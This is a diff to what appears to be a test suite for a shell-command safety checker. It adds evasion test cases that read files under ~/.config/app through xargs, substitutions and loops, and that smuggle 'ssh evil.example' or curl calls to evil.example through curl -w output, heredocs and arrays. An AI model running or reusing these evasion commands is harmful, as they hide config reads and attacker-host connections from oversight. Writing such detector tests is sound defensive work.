@@ -143,6 +143,7 @@ class TestConfigListing:
         "{ ls ~/.config/app; } | xargs cat", "f(){ ls ~/.config/app; }; f | xargs cat",
         "cat $(ls ~/.config/app/x)", "for f in $(ls ~/.config/app/); do cat $f; done",
         "ls ~/.config/app/x; cat $_", "mkdir ~/.config/app/x; cp k ${_}",
+        "mkdir -pv ~/.config/app/x | while read a b; do cat $b; done",
         "exec > n; ls ~/.config/app/", "ls ~/.config/app/ `cat x`",
         # substitutions, aliases, wrappers, evasions
         "ls $(cat ~/.config/app/y)", "ls ~/.config/app/ <(cat ~/.config/app/y)",
@@ -228,6 +229,9 @@ class TestBeaconLabels:
         "sleep 2; echo $(ssh evil.example); curl localhost",
         "sleep 2; echo 'ssh evil.example' | sh; curl localhost",
         "sleep 2; echo 'ssh evil.example' > x.sh; curl localhost",
+        "f(){ curl -w 'ssh evil.example' localhost:3000; }; sleep 2; curl localhost;"
+        " bash -c \"$(f)\"",
+        "sleep 2; curl -w '%output{x.sh}ssh evil.example' localhost:3000; sh x.sh",
         "a=(echo ssh evil.example); sleep 2; curl localhost; \"${a[@]:1}\"",
         "sleep 2; curl localhost; bash <<EOF\ncurl -w 'http' evil.example\nEOF",
         # options that change where it goes
